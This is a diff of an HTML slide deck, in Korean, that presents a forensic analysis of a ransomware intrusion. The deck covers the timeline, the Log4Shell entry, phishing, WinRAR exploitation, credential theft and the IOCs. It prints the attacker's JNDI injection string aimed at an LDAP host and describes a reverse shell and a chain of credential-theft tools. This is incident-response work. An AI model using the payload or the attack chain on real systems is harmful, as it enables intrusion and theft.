@@ -155,17 +155,17 @@ html,body{height:100%;background:#DCEAF5;font-family:"PretendardSub",Pretendard,
 .slide:not(.p05) .rwp.on{border-color:var(--sky);background:var(--sky);color:#fff;box-shadow:0 0 0 7px #3BA0DA22}
 .slide:not(.p05) .rwp.on.r{border-color:var(--alert);background:var(--alert);box-shadow:0 0 0 7px #E5484D22}
 .slide:not(.p05) .rplane{position:absolute;left:0;top:0;font-size:30px;color:var(--navy);margin:-21px 0 0 -15px;line-height:1;will-change:transform;filter:drop-shadow(0 6px 8px #12355b33)}
-.slide:not(.p05) .legs2{display:grid;grid-template-columns:repeat(4,1fr);gap:16px;margin-top:22px}
-.slide:not(.p05) .leg2{background:#fff;border:1px solid var(--line);border-radius:16px;padding:18px 18px 14px;box-shadow:0 8px 22px #12355b10;cursor:pointer;position:relative;overflow:hidden;transition:transform .2s,box-shadow .2s}
+.slide:not(.p05) .legs2{display:grid;grid-template-columns:repeat(5,1fr);gap:14px;margin-top:22px}
+.slide:not(.p05) .leg2{background:#fff;border:1px solid var(--line);border-radius:16px;padding:18px 16px 14px;box-shadow:0 8px 22px #12355b10;cursor:pointer;position:relative;overflow:hidden;transition:transform .2s,box-shadow .2s}
 .slide:not(.p05) .leg2:before{content:"";position:absolute;left:0;top:0;right:0;height:5px;background:var(--sky)}
 .slide:not(.p05) .leg2.r:before{background:var(--alert)}.slide:not(.p05) .leg2.g:before{background:#1C8C5A}
 .slide:not(.p05) .leg2:hover{transform:translateY(-3px);box-shadow:0 14px 30px #12355b22}
 .slide:not(.p05) .leg2 .lt{display:flex;justify-content:space-between;align-items:center;font-size:12px;font-weight:800;letter-spacing:.14em;color:var(--sky)}
 .slide:not(.p05) .leg2.r .lt{color:var(--alert)}.slide:not(.p05) .leg2.g .lt{color:#1C8C5A}
 .slide:not(.p05) .leg2 .lt i{font-style:normal;font-weight:700;letter-spacing:.1em;color:var(--mute);text-transform:uppercase}
-.slide:not(.p05) .leg2>b{display:block;font-size:27px;color:var(--navy);margin:12px 0 12px;letter-spacing:-.03em}
+.slide:not(.p05) .leg2>b{display:block;font-size:24px;line-height:32px;color:var(--navy);margin:12px 0 12px;letter-spacing:-.03em}
 .slide:not(.p05) .leg2 ul{list-style:none;border-top:1px dashed var(--line);padding-top:10px;min-height:86px}
-.slide:not(.p05) .leg2 li{display:flex;gap:8px;font-size:15px;color:var(--ink);line-height:1.4;margin-bottom:7px}
+.slide:not(.p05) .leg2 li{display:flex;gap:8px;word-break:keep-all;font-size:15px;color:var(--ink);line-height:1.4;margin-bottom:7px}
 .slide:not(.p05) .leg2 li em{font:800 12px/1.6 "PretendardSub",Pretendard;font-style:normal;color:var(--sky);flex:none}
 .slide:not(.p05) .leg2.r li em{color:var(--alert)}.slide:not(.p05) .leg2.g li em{color:#1C8C5A}
 .slide:not(.p05) .leg2 .lf{display:flex;justify-content:space-between;align-items:center;margin-top:6px;padding-top:9px;border-top:1px solid var(--line);font-size:12px;color:var(--mute);font-weight:700}
@@ -231,6 +231,13 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
 .p03 figure.p03-fig,.p03 .p03-shots figure{display:flex;flex-direction:column;min-height:0;min-width:0;background:#fff;border:1px solid var(--line);border-radius:12px;padding:6px 6px 4px}
 .p03 figure.p03-fig img,.p03 .p03-shots img{flex:1;min-height:0;width:100%;object-fit:contain}
 .p03 figure.p03-fig figcaption,.p03 .p03-shots figcaption{flex:none;font-size:12px;color:var(--mute);padding-top:3px;white-space:nowrap;overflow:hidden}
+/* 한 단계에 그림 두 장(위아래). --h: 폭 1일 때 두 그림 높이의 합. 카드에 들어가는 가장 큰 폭을 쓰고, --w로 글자 크기를 맞춘다 */
+.p03 .p03-stack{container-type:size;display:flex;flex-direction:column;justify-content:center;gap:4px;min-height:0;min-width:0;background:#fff;border:1px solid var(--line);border-radius:12px;padding:2px 6px}
+.p03 .p03-shots .p03-stack figure{flex:none;align-items:center;border:0;padding:0;background:none}
+.slide.p03 .p03-focus .p03-stack figcaption{line-height:17px;padding-top:1px}
+.p03 .p03-shots .p03-stack img{flex:none;width:calc(min(100cqw,(100cqh - var(--pad,42px))/var(--h))*var(--w,1));height:auto;object-view-box:var(--v)}
+.p03-all .p03 .p03-shots.stk{--pad:80px;grid-template-rows:minmax(0,2.4fr) minmax(0,1fr)}
+@media print{.slide.p03 .p03-shots.stk{--pad:80px;grid-template-rows:minmax(0,2.4fr) minmax(0,1fr)}}
 .p03 .p03-src{flex:none;margin-top:10px;font-size:13px;color:var(--mute);line-height:1.5;white-space:nowrap}
 .p03 .p03-src b{color:var(--navy);margin-right:6px}
 /* 공격 항로 (보고서 assets/report/2-attack-path.png를 옮긴 그림). .f 9개(화살표)가 순서대로 켜지고, 상자·국면·시간줄은 :has()로 그 상태를 따라간다 */
@@ -274,11 +281,11 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
 .p03 .p03-ar .show path.d2{transition-delay:.5s}
 .p03 .p03-ar .show path.h{opacity:1;transition:opacity .15s .5s}
 .p03 .p03-ar .show path.h.d2{transition-delay:1s}
-.p03 .p03-tm{left:0;top:379px;width:1112px;height:99px;border-radius:9px;overflow:hidden}
-.p03 .p03-tm:after{content:"";position:absolute;inset:0;border:1px solid #d7dee8;border-radius:9px}
+.p03 .p03-tm{left:0;top:379px;width:1112px;height:99px}
 .p03 .p03-tm>*{position:absolute;top:0}
-.p03 .p03-tm .bg{height:100%;background:var(--g)}
-.p03 .p03-tm .bg+.bg{border-left:1px solid #dce4ea}
+.p03 .p03-tm .bg{height:100%;box-sizing:border-box;border:1px solid var(--e);background:var(--g)}
+.p03 .p03-tm .bg+.bg{border-left:0}
+.p03 .p03-tm .bg.c1{border-radius:9px 0 0 9px}.p03 .p03-tm .bg.c4{border-radius:0 9px 9px 0}
 .p03 .p03-tm svg{left:0;width:1112px;height:99px;fill:none;stroke-width:3}
 .p03 .p03-tm path{stroke:var(--c)}
 .p03 .p03-tm ol{left:0;list-style:none}
@@ -338,13 +345,13 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
 :root:not(.p03-all) .p03 .p03-ev>li:is(:first-child,.show):not(:has(+.show))>*{opacity:1}
 :root:not(.p03-all) .p03 .p03-ev>li:is(:first-child,.show):not(:has(+.show))>ul{display:block}
 :root:not(.p03-all) .p03 .p03-focus .p03-shots{grid-template:minmax(0,1fr)/minmax(0,1fr)}
-:root:not(.p03-all) .p03 .p03-focus figure{grid-area:1/1;transition:opacity .25s,visibility .25s}
+:root:not(.p03-all) .p03 .p03-focus .p03-shots>*{grid-area:1/1;transition:opacity .25s,visibility .25s}
 :root:not(.p03-all) .p03 .p03-focus img{object-view-box:var(--v)}
-:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(2).show)) figure:nth-child(2),
-:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(3).show)) figure:nth-child(3),
-:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(4).show)) figure:nth-child(4),
-:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(5).show)) figure:nth-child(5),
-:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(6).show)) figure:nth-child(6){opacity:0;visibility:hidden}
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(2).show)) .p03-shots>:nth-child(2),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(3).show)) .p03-shots>:nth-child(3),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(4).show)) .p03-shots>:nth-child(4),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(5).show)) .p03-shots>:nth-child(5),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(6).show)) .p03-shots>:nth-child(6){opacity:0;visibility:hidden}
 :root:not(.p03-all) .p03 .p03-focus.dense .p03-ev ul{margin-top:4px}
 :root:not(.p03-all) .p03 .p03-focus.dense .p03-ev ul li{padding:0}
 /* 사건이 2개뿐인 장: 왼쪽을 좁히고 글자를 키운다 */
@@ -366,6 +373,13 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
 .p03 .p03-tbl td.s{font-size:12px;color:var(--mute)}
 /* 악성코드 운송장 */
 .p03 .p03-mal{flex:1;min-height:0;display:grid;grid-template-columns:540px minmax(0,1fr);gap:18px}
+.p03 .p03-capa{grid-template:minmax(0,1fr)/minmax(0,1fr)}
+/* capa: 넘길 때는 오른쪽 사진 3장 자리를 덮고, 전체 보기(?all·인쇄)에서는 아래에 나란히 */
+.p03 .p03-mal:has(.p03-capa){grid-template-rows:minmax(0,1.3fr) minmax(0,1fr)}.p03 .p03-mal:has(.p03-capa)>.awb{grid-row:1/3}
+@media screen{:root:not(.p03-all) .p03 .p03-mal:has(.p03-capa){grid-template-rows:minmax(0,1fr)}
+:root:not(.p03-all) .p03 .p03-mal:has(.p03-capa)>.awb{grid-row:1}
+:root:not(.p03-all) .p03 .p03-mal:has(.p03-capa)>.p03-shots{grid-area:1/2}
+:root:not(.p03-all) .p03 .p03-shots:has(+.p03-capa.show){opacity:0;visibility:hidden}}
 .slide.p03 .awb .body div.w{grid-column:1/3}
 .slide.p03 .awb .body{grid-template-columns:1fr}
 .slide.p03 .awb .body div{padding:4px 16px;border-right:0}
@@ -392,7 +406,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
 .p03 .board.p03-board .hd{height:34px}
 </style>
  <section class="slide photo p03" data-title="간지 · 분석" data-key="p03-divider" style="background-image:url(../assets/photo/photo-analysis.jpg)"><div class="in">
-  <div class="sn">05</div><div class="eyebrow">Analysis</div><h1>9번의 경유,<br><em>공격 항로</em>를<br>추적하다</h1><p class="lead">2026-12-10 18:02:01 ~ 18:50:12 (약 48분)<br>웹 서버 침투로 시작해, 사칭 메일로 업무 PC를 감염시키고, 파일 암호화 및 RDP 종료까지 약 48분이 걸린다.</p></div></section>
+  <div class="sn">05</div><div class="eyebrow">Analysis</div><h1>9번의 경유,<br><em>공격 항로</em>를<br>추적하다</h1><p class="lead">2026-12-10 18:02:01 ~ 18:50:12 (약 48분)<br>웹 서버 침투로 시작해, 피싱 메일로 업무 PC를 감염시키고, 파일 암호화 및 RDP 종료까지 약 48분이 걸린다.</p></div></section>
 
  <!-- 7 분석: 공격 흐름 (보고서 2장) -->
  <section class="slide p03" data-title="분석 · 공격 흐름" data-key="p03-flow">
@@ -425,9 +439,9 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
      <g class="f s8 c4"><path pathLength="1" d="M807.6 219.1L850.7 219.1"/><path class="h" d="M856.7 219.1L847.7 214.9L850.1 219.1L847.7 223.3z"/><circle cx="831.9" cy="219.1" r="11.5"/><text class="c" x="831.9" y="224.1">8</text></g>
      <g class="f s9 c4"><path pathLength="1" d="M625.2 316.1L850.7 316.1"/><path class="h" d="M856.7 316.1L847.7 311.9L850.1 316.1L847.7 320.3z"/><circle cx="735.9" cy="316.1" r="11.5"/><text class="c" x="735.9" y="321.1">9</text></g>
     </svg>
-   <div class="p03-tm"><div class="bg c1" style="left:0px;width:247.4px"></div><div class="bg c2" style="left:247.4px;width:368.8px"></div><div class="bg c3" style="left:616.1px;width:122.6px"></div><div class="bg c4" style="left:738.7px;width:373.3px"></div>
-    <svg viewBox="0 0 1112 99"><g class="l2"><path class="c1" d="M63.3 19H186.4"/></g><g class="l3"><path class="c1" d="M186.4 19H247.4"/><path class="c2" d="M247.4 19H308.9"/></g><g class="l4"><path class="c2" d="M308.9 19H431.5"/></g><g class="l5"><path class="c2" d="M431.5 19H554.6"/></g><g class="l6"><path class="c2" d="M554.6 19H616.1"/><path class="c3" d="M616.1 19H677.1"/></g><g class="l7"><path class="c3" d="M677.1 19H738.7"/><path class="c4" d="M738.7 19H800.3"/></g><g class="l8"><path class="c4" d="M800.3 19H922.8"/></g><g class="l9"><path class="c4" d="M922.8 19H1042.5"/></g></svg>
-    <ol><li class="c1" style="left:63.3px"><div class="l1"><i>1</i><span>18:02~05</span><b>정찰 ·<br>Log4Shell</b></div></li><li class="c1" style="left:186.4px"><div class="l2"><i>2</i><span>18:07</span><b>DB 정보<br>조회</b></div></li><li class="c2" style="left:308.9px"><div class="l3"><i>3</i><span>18:10</span><b>사칭 메일<br>발송</b></div></li><li class="c2" style="left:431.5px"><div class="l4"><i>4</i><span>18:11</span><b>악성 ZIP<br>실행</b></div></li><li class="c2" style="left:554.6px"><div class="l5"><i>5</i><span>18:15</span><b>RDP ·<br>도구 반입</b></div></li><li class="c3" style="left:677.1px"><div class="l6"><i>6</i><span>18:19~35</span><b>AD 권한<br>상승</b></div></li><li class="c4" style="left:800.3px"><div class="l7"><i>7</i><span>18:37</span><b>워터링 홀<br>변조</b></div></li><li class="c4" style="left:922.8px"><div class="l8"><i>8</i><span>18:42</span><b>DC01 암호화<br><em>(1개)</em></b></div></li><li class="c4" style="left:1042.5px"><div class="l9"><i>9</i><span>18:48~50</span><b>FS01·PC01<br><em>암호화 (100개)</em></b></div></li></ol></div>
+   <div class="p03-tm"><div class="bg c1" style="left:0px;width:307.2px"></div><div class="bg c2" style="left:307.2px;width:341.7px"></div><div class="bg c3" style="left:648.9px;width:168.9px"></div><div class="bg c4" style="left:817.8px;width:294.2px"></div>
+    <svg viewBox="0 0 1112 99"><g class="l2"><path class="c1" d="M76 19H227.9"/></g><g class="l3"><path class="c1" d="M227.9 19H307.2"/><path class="c2" d="M307.2 19H366.4"/></g><g class="l4"><path class="c2" d="M366.4 19H478.1"/></g><g class="l5"><path class="c2" d="M478.1 19H589.7"/></g><g class="l6"><path class="c2" d="M589.7 19H648.9"/><path class="c3" d="M648.9 19H733.4"/></g><g class="l7"><path class="c3" d="M733.4 19H817.8"/><path class="c4" d="M817.8 19H865"/></g><g class="l8"><path class="c4" d="M865 19H949"/></g><g class="l9"><path class="c4" d="M949 19H1050"/></g></svg>
+    <ol><li class="c1" style="left:76px"><div class="l1"><i>1</i><span>18:02~05</span><b>정찰 ·<br>Log4Shell</b></div></li><li class="c1" style="left:227.9px"><div class="l2"><i>2</i><span>18:07</span><b>DB 정보<br>조회</b></div></li><li class="c2" style="left:366.4px"><div class="l3"><i>3</i><span>18:10</span><b>피싱 메일<br>발송</b></div></li><li class="c2" style="left:478.1px"><div class="l4"><i>4</i><span>18:11</span><b>악성 ZIP<br>실행</b></div></li><li class="c2" style="left:589.7px"><div class="l5"><i>5</i><span>18:15</span><b>RDP ·<br>도구 반입</b></div></li><li class="c3" style="left:733.4px"><div class="l6"><i>6</i><span>18:19~35</span><b>AD 권한<br>상승</b></div></li><li class="c4" style="left:865px"><div class="l7"><i>7</i><span>18:37</span><b>워터링 홀<br>변조</b></div></li><li class="c4" style="left:949px"><div class="l8"><i>8</i><span>18:42</span><b>DC01 암호화<br><em>(1개)</em></b></div></li><li class="c4" style="left:1050px"><div class="l9"><i>9</i><span>18:48~50</span><b>FS01·PC01<br><em>암호화 (100개)</em></b></div></li></ol></div>
   </div>
  </section>
  <script>
@@ -446,20 +460,26 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
    <div class="p03-facts">
     <ol class="p03-ev">
      <li><b>18:04:31</b><strong>JNDI 문자열을 넣은 요청</strong>
-      <ul><li>X-Api-Version 헤더에 JNDI 문자열</li><li><code>${jndi:ldap://10.30.10.20:1389/...}</code></li><li>부록 D: 서버 실행 기록이 없다 (실패)</li></ul></li>
+      <ul><li>X-Api-Version 헤더에 JNDI 문자열</li><li><code>${jndi:ldap://10.30.10.20:1389/...}</code></li></ul></li>
      <li class="f"><b>18:05:33</b><strong>웹 서버에서 리버스 셸 실행</strong>
       <ul><li>java → python3 → bash 리버스 셸 → 10.30.10.20:4444</li></ul></li>
-     <li class="f"><b class="h">해독</b><strong>인코딩된 셸 코드 디코딩</strong>
+     <li class="f"><b class="h">디코딩</b><strong>인코딩된 셸 코드 디코딩</strong>
       <ul><li>python3에 전달된 코드 (CyberChef)</li><li><b class="h">IOC</b> 10.30.10.20 · LDAP 1389 · 리버스 셸 4444 (부록 A)</li></ul></li>
     </ol>
    </div>
-   <div class="p03-shots g3b">
-    <figure><img data-zoom src="../assets/report/3.1-alb-access-log.png" style="--v:inset(23.48% 0% 0% 36.02%)" alt=""><figcaption>3.1 · ALB 접근 로그의 공격자 요청 (Timeline Explorer)</figcaption></figure>
-    <figure><img data-zoom src="../assets/report/3.1-audit-reverse-shell.png" style="--v:inset(0% 0% 0% 11.11%)" alt=""><figcaption>3.1 · 리버스 셸 실행 기록 (Timeline Explorer, audit.log)</figcaption></figure>
+   <div class="p03-shots g3b stk">
+    <div class="p03-stack" style="--h:.352">
+     <figure style="--w:.87"><img data-zoom src="../assets/report/3.1-alb-access-log.png" style="--v:inset(76.65% 0% 0% 35.8%)" alt=""><figcaption>3.1 · ALB 접근 로그의 공격자 요청 (Timeline Explorer, ALB access log)</figcaption></figure>
+     <figure><img data-zoom src="../assets/fb2-image19.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.1 · 헤더의 JNDI 문자열 (Timeline Explorer, app.log)</figcaption></figure>
+    </div>
+    <div class="p03-stack" style="--h:.336">
+     <figure><img data-zoom src="../assets/fb2-image7.png" style="--v:inset(0% 0% 85.78% 0%)" alt=""><img data-zoom src="../assets/fb2-image7.png" style="--v:inset(25.59% 0% 19.19% 0%)" alt=""><figcaption style="padding-top:3px">3.1 · 웹 앱(PID 563) 기동 기록 (Timeline Explorer, audit.log)</figcaption></figure>
+     <figure><img data-zoom src="../assets/report/3.1-audit-reverse-shell.png" style="--v:inset(0% 11.11% 91.7% 0%)" alt=""><img data-zoom src="../assets/report/3.1-audit-reverse-shell.png" style="--v:inset(31.46% 11.11% 36.92% 0%)" alt=""><figcaption style="padding-top:3px">3.1 · 리버스 셸 실행 기록 (Timeline Explorer, audit.log)</figcaption></figure>
+    </div>
     <figure><img data-zoom src="../assets/report/3.1-cyberchef-decode.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.1 · 인코딩 코드 디코딩 (CyberChef)</figcaption></figure>
    </div>
   </div>
-  <p class="p03-src"><b>도구·로그</b>ALB 접근 로그(AWS-006) · 웹 루트 볼륨 이미지(DSK-AWS-001)의 audit 로그·nginx 접근 로그·애플리케이션 로그 · Timeline Explorer · CyberChef · 시각 KST</p>
+  <p class="p03-src"><b>도구·로그</b>ALB 접근 로그(AWS-006) · 웹 루트 볼륨 이미지(DSK-AWS-001)의 audit 로그·nginx 접근 로그·애플리케이션 로그 · Timeline Explorer · CyberChef · 시각 KST<br>원본 시각 UTC · app.log (09:04:31 = KST 18:04:31)</p>
  </section>
 
  <!-- 03-04 DB 조회 (3.2) -->
@@ -483,22 +503,25 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   <p class="p03-src"><b>도구·로그</b>웹 서버 audit 로그(DSK-AWS-001) · SKY-DB01 MariaDB 쿼리 로그 general.log(TRI-DB-001) · Timeline Explorer · 시각 KST<br>원본 시각 UTC · general.log (9:07:04 = KST 18:07:04)</p>
  </section>
 
- <!-- 03-05 사칭 메일 (3.3) -->
- <section class="slide p03 p03-col" data-title="분석 · 사칭 메일" data-key="p03-mail">
-  <div class="eyebrow">05 · Analysis · Step 3 · 3.3</div><h2 class="p03-h">사칭 메일 <em>발송</em></h2>
+ <!-- 03-05 피싱 메일 (3.3) -->
+ <section class="slide p03 p03-col" data-title="분석 · 피싱 메일" data-key="p03-mail">
+  <div class="eyebrow">05 · Analysis · Step 3 · 3.3</div><h2 class="p03-h">피싱 메일 <em>발송</em></h2>
   <p class="p03-key">웹 서버가 직원 이준호(lee.jh) 명의로 보낸 메일을, 메일 서버가 인증 없이 받아 큐에 넣었다.</p>
   <div class="p03-body p03-focus">
    <div class="p03-facts">
     <ol class="p03-ev">
      <li><b>18:10:30~<br>18:10:40</b><strong>swaks·압축파일 준비</strong>
       <ul><li><b>18:10:30</b> GitHub에서 swaks 내려받기 → chmod +x (18:10:31)</li><li><b>18:10:39~18:10:40</b> 10.30.10.20:8888/settlement.zip → /tmp/12월 결산 제출 문서.zip으로 복사</li></ul></li>
-     <li class="f"><b>18:11:04</b><strong>사칭 메일 접수</strong>
-      <ul><li><b>18:10:58</b> swaks로 lee.jh 명의 메일을 <span style="white-space:nowrap">EMP-014(강현우)</span>에게 발송 (첨부 12월 결산 제출 문서.zip)</li><li><b>18:11:04</b> hMailServer가 인증 없이 접수 → Queued</li></ul></li>
+     <li class="f"><b>18:10:58</b><strong>swaks로 피싱 메일 발송</strong>
+      <ul><li>swaks로 lee.jh 명의 메일을 <span style="white-space:nowrap">EMP-014(강현우)</span>에게 발송 (첨부: 12월 결산 제출 문서.zip)</li></ul></li>
+     <li class="f"><b>18:11:04</b><strong>피싱 메일 접수</strong>
+      <ul><li>hMailServer가 인증 없이 접수 → Queued</li></ul></li>
     </ol>
    </div>
-   <div class="p03-shots g2">
+   <div class="p03-shots g3">
     <figure><img data-zoom src="../assets/report/3.3-swaks-zip-prep.png" style="--v:inset(0% 0% 0% 22.14%)" alt=""><figcaption>3.3 · audit 로그의 swaks 다운로드 및 악성 압축파일 준비 (Timeline Explorer, audit_exec.csv)</figcaption><p class="p03-ioc"><b>IOC</b>/tmp/swaks · /tmp/settlement.zip · 12월 결산 제출 문서.zip SHA-256 <code>40AC683CFB5ACF54F86A2D9D0A52F97D0CF4C7D7C5F765C40FA80C181FFD115D</code></p></figure>
-    <figure><img data-zoom src="../assets/report/3.3-hmailserver-accept.png" style="--v:inset(31.88% 14.46% 0% 20.51%)" alt=""><figcaption>3.3 · hMailServer 로그의 사칭 메일 접수 기록 (hmailserver_2026-12-10.log)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image10.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.3 · audit 로그의 swaks 피싱 메일 발송 명령 (Timeline Explorer, audit_exec.csv)</figcaption></figure>
+    <figure><img data-zoom src="../assets/report/3.3-hmailserver-accept.png" style="--v:inset(31.88% 14.46% 0% 20.51%)" alt=""><figcaption>3.3 · hMailServer 로그의 피싱 메일 접수 기록 (hmailserver_2026-12-10.log)</figcaption></figure>
    </div>
   </div>
   <p class="p03-src"><b>도구·로그</b>swaks(메일 발송 도구) · 웹 서버 audit 로그(audit_exec.csv) · SKY-DC01 hMailServer 로그(ADD-DC-001) · 시각 KST<br>원본 시각 UTC-8 · hMailServer 로그 (01:11:04 = KST 18:11:04)</p>
@@ -511,7 +534,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   <div class="p03-body p03-focus tight" style="--fp:520px">
    <div class="p03-facts">
     <ol class="p03-ev">
-     <li><b>18:11:48~<br>18:11:54</b><strong>압축파일 열기에서 악성 파일 실행까지</strong>
+     <li><b>18:11:33~<br>18:11:54</b><strong>압축파일 저장에서 악성 파일 실행까지</strong>
       <ul><li><b>18:11:33</b> Downloads에 zip 생성 (Thunderbird 저장 정황)</li><li><b>18:11:48</b> WinRAR로 zip 열림</li><li><b>18:11:53.886</b> Temp\Rar$DIa2992.5027\에 전개</li><li><b>18:11:54</b> cmd(report.pdf .cmd) → LiOUGKWO.exe 실행</li></ul></li>
      <li class="f"><b class="h">취약점</b><strong>WinRAR 6.22 취약 버전</strong>
       <ul><li>CVE-2023-38831 · SOFTWARE 하이브에서 확인</li></ul></li>
@@ -555,18 +578,18 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
  <!-- 03-08 RDP 장악과 도구 반입 (3.5) -->
  <section class="slide p03 p03-col" data-title="분석 · RDP 장악과 도구 반입" data-key="p03-rdp">
   <div class="eyebrow">05 · Analysis · Step 5 · 3.5</div><h2 class="p03-h">RDP 장악과 <em>도구 반입</em></h2>
-  <p class="p03-key">공격자가 10.30.10.20에서 EMP-014 계정으로 RDP에 접속하고, 18:18:58부터 공격 도구를 내려받는다.</p>
+  <p class="p03-key">공격자가 10.30.10.20에서 EMP-014 계정으로 RDP에 접속하고, 18:18:54부터 공격 도구를 내려받는다.</p>
   <div class="p03-body p03-focus tight">
    <div class="p03-facts">
     <ol class="p03-ev">
      <li><b>18:15:57</b><strong>RDP 접속, <span style="white-space:nowrap">EMP-014 세션 장악</span></strong>
       <ul><li><b>18:15:46</b> 방화벽 rdp 기록 (출발 포트 48810)</li><li><b>18:15:57</b> EMP-014 콘솔 세션을 10.30.10.20이 넘겨받음 (18:15:51 기존 연결 대체)</li></ul></li>
      <li class="f"><b>18:18:54~<br>18:33:25</b><strong>공격 도구 다운로드 (10.30.10.20:8080)</strong>
-      <ul><li><b>18:18:54</b> 방화벽 http.log 990,200 B (SharpHound.exe)</li><li><b>18:18:58</b> curl로 SharpHound.exe 다운로드 (Sysmon 1)</li><li><b>18:27:09</b> 방화벽 http.log 46,848 B (<span style="white-space:nowrap">Invoke-Kerberoast.ps1</span>, 부록 D)</li><li><b>18:33:25</b> 방화벽 http.log 1,043,900 B (mimikatz.exe, 부록 D)</li></ul></li>
+      <ul><li><b>18:18:54</b> SharpHound.exe 990,200 B (curl/8.13.0)</li><li><b>18:27:09</b> 방화벽 http.log 46,848 B (<span style="white-space:nowrap">Invoke-Kerberoast.ps1</span>, 부록 D)</li><li><b>18:33:25</b> 방화벽 http.log 1,043,900 B (mimikatz.exe, 부록 D)</li></ul></li>
     </ol>
    </div>
    <div class="p03-shots g2">
-    <figure><img data-zoom src="../assets/report/3.5-rdp-logon.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.5 · 10.30.10.20 RDP 접속 기록 (이벤트 뷰어, LocalSessionManager 이벤트 ID 25)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image5.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.5 · 10.30.10.20 RDP 접속 기록 (이벤트 뷰어, LocalSessionManager 이벤트 ID 25)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/3.5-tool-download.png" style="--v:inset(0% 7.98% 0% 22.35%)" alt=""><figcaption>3.5 · 방화벽 HTTP 로그의 공격 도구 다운로드 요청 (Suricata http.log)</figcaption><p class="p03-ioc"><b>IOC</b>10.30.10.20 (RDP 출발지) · 10.30.10.20:8080 (도구 배포)</p></figure>
    </div>
   </div>
@@ -574,35 +597,72 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
  </section>
 
  <!-- 03-09 계정 탈취 (3.6) -->
- <section class="slide p03 p03-col" data-title="분석 · 계정 탈취" data-key="p03-account">
-  <div class="eyebrow">05 · Analysis · Step 6 · 3.6</div><h2 class="p03-h">계정 <em>탈취</em></h2>
-  <p class="p03-key">일반 계정(EMP-014)으로 도메인 정보를 수집해 반출하고, Kerberoasting과 Mimikatz로 상위 계정의 자격증명을 탈취한다.</p>
+ <section class="slide p03 p03-col" data-title="분석 · 계정 탈취 ① 도메인 정보 수집·반출" data-key="p03-account">
+  <div class="eyebrow">05 · Analysis · Step 6 · 3.6</div><h2 class="p03-h">계정 탈취 ① <em>도메인 정보 수집·반출</em></h2>
+  <p class="p03-key">일반 계정(EMP-014)으로 도메인 정보를 수집해 클립보드로 반출한다.</p>
   <div class="p03-body p03-focus">
    <div class="p03-facts">
     <ol class="p03-ev">
      <li><b>18:19:12</b><strong>SharpHound로 도메인 정보 수집</strong>
-      <ul><li>PC01 · Hayabusa SharpHound 실행 룰로 탐지</li></ul></li>
+      <ul><li>PC01 · Sysmon 1, EMP-014 계정으로 SharpHound -c All 실행</li></ul></li>
      <li class="f"><b>18:21:04</b><strong>수집 결과를 클립보드로 반출</strong>
-      <ul><li>SharpHound 결과 zip을 Base64로 바꿔 클립보드 복사(clip.exe)</li><li>RDP 클립보드로 반출한 것으로 판단</li></ul></li>
-     <li class="f"><b>18:27:35</b><strong>svc_backup RC4 서비스 티켓 요청 (Kerberoasting)</strong>
-      <ul><li><b>18:27:14</b> PC01 · Invoke-Kerberoast 실행</li><li>DC01 · 서비스 티켓 3건 요청 (EMP-011·svc_backup RC4, EMP-011도 티켓 크랙, svc_wms는 미탈취)</li><li><b>18:29:33</b> runas /user:SKYLOGIS\EMP-011 → <b>18:29:37</b> EMP-011 cmd 생성</li></ul></li>
-     <li class="f"><b>18:33:41</b><strong>Mimikatz로 Administrator 해시 획득</strong>
-      <ul><li><b>18:31:19</b> runas /user:SKYLOGIS\svc_backup → <b>18:31:29</b> 관리자 cmd 획득</li><li>PC01 · svc_backup 계정으로 Mimikatz 실행</li></ul></li>
+      <ul><li>SharpHound 결과 zip을 Base64로 바꿔 클립보드 복사 (clip.exe)</li><li>RDP 클립보드로 반출한 것으로 판단</li></ul></li>
     </ol>
    </div>
-   <div class="p03-shots">
+   <div class="p03-shots g2">
     <figure><img data-zoom src="../assets/report/3.6-sharphound-exec.png" style="--v:inset(0% 6% 0% 0%)" alt=""><figcaption>3.6 · SharpHound 실행 기록 (이벤트 뷰어, Sysmon 1)</figcaption></figure>
-    <figure><img data-zoom src="../assets/report/3.6-base64-clipboard.png" style="--v:inset(0% 30.5% 0% 0%)" alt=""><figcaption>3.6 · Base64 변환·클립보드 복사 (PowerShell 4104)</figcaption></figure>
